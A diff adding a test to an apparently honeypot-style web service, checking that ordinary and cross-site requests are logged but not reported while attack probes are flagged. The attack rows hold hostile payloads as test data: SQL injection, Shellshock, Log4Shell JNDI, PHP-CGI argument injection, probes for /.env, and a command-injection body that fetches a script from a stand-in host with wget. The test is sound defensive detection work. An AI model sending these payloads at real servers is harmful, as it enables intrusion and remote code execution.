@@ -208,6 +208,53 @@ function runTests() {
         } finally { c.stop(); }
     });
 
+    // ── Audit 2026-12-22, A3: ordinary visits are logged but never reported ──
+    test('ordinary visits and requests embedded by another site are logged, not reported', async () => {
+        const c = await startChild('http', { edge: EDGE });
+        const host = 'decoy.example';
+        try {
+            const rows = [
+                // [method, path, headers, reported]
+                ['GET', '/', {}, false],
+                ['GET', '/?utm_source=x', {}, false],
+                ['GET', '/index.html', {}, false],
+                ['GET', '/favicon.ico', {}, false],
+                ['GET', '/apple-touch-icon-precomposed.png', {}, false],
+                ['GET', '/sitemap.xml', {}, false],
+                ['GET', '/.well-known/security.txt', {}, false],
+                ['GET', '/some-unknown-page', {}, false],
+                // What a third-party page can make a visitor's browser send
+                ['GET', '/.env', { accept: 'image/avif,image/webp,*/*;q=0.8' }, false],
+                ['GET', '/wp-admin', { 'sec-fetch-site': 'cross-site' }, false],
+                ['GET', '/wp-content/x.php', { referer: 'http://other.example/page' }, false],
+                ['POST', '/cgi-bin/x.cgi', { origin: 'http://other.example' }, false],
+                ['POST', '/cgi-bin/y.cgi', { origin: 'null' }, false],
+                // Attacks
+                ['GET', '/.env', {}, true],
+                ['GET', '/.env', { referer: `http://${host}:80/`, origin: `http://${host}`, 'sec-fetch-site': 'same-origin', accept: 'text/html' }, true],
+                ['GET', '/.env', { referer: 'not a url' }, true],
+                ['GET', '/wp-admin', {}, true],
+                ['GET', '/wp-content/x.php', {}, true],
+                ['GET', '/cgi-bin/x.cgi', {}, true],
+                ['GET', '/?id=1+union+select+1', {}, true],
+                ['GET', '/', { 'user-agent': '() { :; }; echo x' }, true],
+                ['GET', '/?x=$%7Bjndi:ldap://x.invalid/a}', {}, true],
+                ['GET', '/index.php?%ADd+allow_url_include%3d1', {}, true],
+                ['POST', '/unknown-form', {}, true, 'host=;wget+http://203.0.113.99/x.sh']
+            ];
+            for (const [i, [method, p, headers, reported, body]] of rows.entries()) {
+                const name = `${method} ${p} ${JSON.stringify(headers)}`;
+                const ip = `203.0.113.${100 + i}`;
+                await request(c.port, { method, path: p, body, headers: { host, 'content-type': 'text/plain', 'x-honeyai-edge': EDGE, 'x-forwarded-for': ip, ...headers } });
+                assert.ok(await waitFor(() => c.events().find(e => e.ip === ip && e.path === p)), `${name}: logged`);
+                if (reported) assert.ok(await waitFor(() => c.reports().some(r => r.ip === ip)), `${name}: reported`);
+            }
+            await delay(100);
+            const innocent = rows.map((r, i) => (r[3] ? null : `203.0.113.${100 + i}`));
+            assert.deepEqual(c.reports().filter(r => innocent.includes(r.ip)), []);
+        } finally { c.stop(); }
+    });
+
     // ── Point 5: Host in the Apache 403/404 footers ──────────────────────────
     test('403/404 footers never echo Host through the Vercel proxy', async () => {
         const c = await startChild('http', { vercel: VERCEL, edge: EDGE });
